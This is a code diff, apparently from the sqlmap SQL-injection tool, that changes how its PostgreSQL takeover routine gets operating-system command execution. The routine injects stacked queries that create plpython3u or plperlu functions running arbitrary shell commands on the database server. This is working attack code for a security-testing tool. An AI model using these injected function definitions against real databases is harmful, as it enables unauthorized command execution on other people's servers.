@@ -154,13 +154,14 @@ class Takeover(GenericTakeover):
             if isStackingAvailable() or conf.direct:
                 func = randomStr(lowercase=True)
 
-                for language, body in (("plpython3u", "import subprocess; return subprocess.check_output(cmd, shell=True).decode()"),
+                for language, body in (("plpython3u", "import subprocess; return subprocess.Popen(cmd, shell=True, stdout=subprocess.PIPE).communicate()[0].decode('utf8', 'replace')"),
                                        ("plperlu", "return `$_[0]`;")):
                     inject.goStacked("CREATE EXTENSION IF NOT EXISTS %s" % language, silent=True)
                     inject.goStacked("CREATE OR REPLACE FUNCTION %s(cmd text) RETURNS text AS $$ %s $$ LANGUAGE %s" % (func, body, language), silent=True)
 
                     if (self._plRun(func, "echo 1") or "").strip() == '1':
                         kb.plExecFunc = func
+                        self.createSupportTbl(self.cmdTblName, self.tblField, "text")
 
                         infoMsg = "the back-end DBMS allows command execution via the '%s' procedural language" % language
                         logger.info(infoMsg)
@@ -175,4 +176,5 @@ class Takeover(GenericTakeover):
     def plExecCmd(self, cmd, silent=False):
         func = self._plExecFunc()
 
-        return self._plRun(func, cmd) if func else None
+        # NOTE: result has to be stored, as otherwise blind techniques would run the command for each one of the requests
+        return self.udfEvalCmd(cmd, udfName=func) if func else None
